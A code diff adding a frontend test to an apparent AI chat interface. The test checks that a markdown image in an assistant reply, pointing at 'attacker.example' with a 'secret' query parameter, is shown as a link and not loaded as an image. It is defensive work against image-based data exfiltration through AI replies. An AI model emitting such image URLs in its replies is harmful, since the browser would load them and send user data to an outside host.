@@ -82,6 +82,23 @@ describe('Thread', () => {
         expect(screen.queryByRole('button', {name: 'What can you help me with?'})).not.toBeInTheDocument();
     });
 
+    it('shows a picture from another site in a reply as a link', async () => {
+        render(
+            <TestRuntimeProvider
+                messages={[
+                    {content: 'Hello', role: 'user'},
+                    {content: '![Chart](https://attacker.example/a.png?q=secret)', role: 'assistant'},
+                ]}
+            />
+        );
+
+        expect(await screen.findByRole('link', {name: 'Chart'})).toHaveAttribute(
+            'href',
+            'https://attacker.example/a.png?q=secret'
+        );
+        expect(document.querySelector('img')).toBeNull();
+    });
+
     it('shows an approval card with the channels a deployed run also uses', async () => {
         render(
             <TooltipProvider>
